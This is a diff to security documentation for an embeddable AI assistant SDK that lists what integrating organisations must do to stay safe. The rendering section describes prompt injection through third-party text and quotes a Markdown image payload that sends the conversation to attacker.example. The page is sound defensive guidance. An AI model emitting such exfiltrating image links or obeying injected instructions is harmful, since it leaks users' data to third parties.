@@ -9,15 +9,11 @@ What an Organization must do for [the guarantee](guarantee.md) to hold. **None o
 
 ## 1. Confirm every side effect on a card that shows the real arguments
 
-**Not enforced by the service.**
-
 Every Client Tool that changes something (creates, sends, pays, deletes) asks the End User to confirm in the Organization's own UI, on a card built from the actual arguments of the call, not from the model's description of them. If the End User declines, the handler throws `ToolDeclined` (from `@usewisp/embed-sdk/toolRound`) and does nothing.
 
 **Why.** The model can be wrong, and text from third parties (a customer name, a product description, a document) can carry instructions. The End User's approval is the only check that the operation is the one they want, and it only covers what the card shows. A card that shows the model's retelling ("Archive the old projects") lets the real call carry anything.
 
 ## 2. Check the End User's permissions in the Organization's API on every Client Tool call
-
-**Not enforced by the service.**
 
 The handler calls the Organization's API as the signed-in End User, and that API checks the End User's permissions on every call, as it does for the Organization's own UI.
 
@@ -25,15 +21,11 @@ The handler calls the Organization's API as the signed-in End User, and that API
 
 ## 3. Put no secrets in prompts or Prompt Variables
 
-**Not enforced by the service.**
-
 A prompt template and its Prompt Variables hold nothing the End User must not see: no API keys, internal URLs, other users' data or confidential rules.
 
 **Why.** A determined End User can make any model repeat its prompt. Everything in the prompt is, in practice, readable by every End User of that Assistant, and Prompt Variables by the End User they were minted for.
 
 ## 4. Leave out of tool results what the model must not see
-
-**Not enforced by the service.**
 
 A Client Tool returns only what the model needs to answer. Fields the End User may not see, other End Users' data and secrets stay out of the result.
 
@@ -41,15 +33,11 @@ A Client Tool returns only what the model needs to answer. Fields the End User m
 
 ## 5. Render replies without raw HTML or outside resources
 
-**Not enforced by the service.**
-
 Replies are Markdown, and neither the SDK nor the React package renders them. The Organization renders them without raw HTML and without loading images or any other resource from outside its own origins. Links stay links the End User has to click.
 
 **Why.** An injected instruction can make the model write an image whose URL carries the End User's data, for example `![](https://attacker.example/?q=<the conversation>)`. A renderer that loads that image sends the data to the third party without anyone clicking. Raw HTML adds scripts, forms and tracking pixels to the same problem.
 
 ## 6. Read-like Client Tool handlers do not send their arguments to third parties
-
-**Not enforced by the service.**
 
 A handler that only reads (a search, a lookup, a preview) sends its arguments to the Organization's own API and nowhere else: no third-party search, analytics or logging service gets them.
 
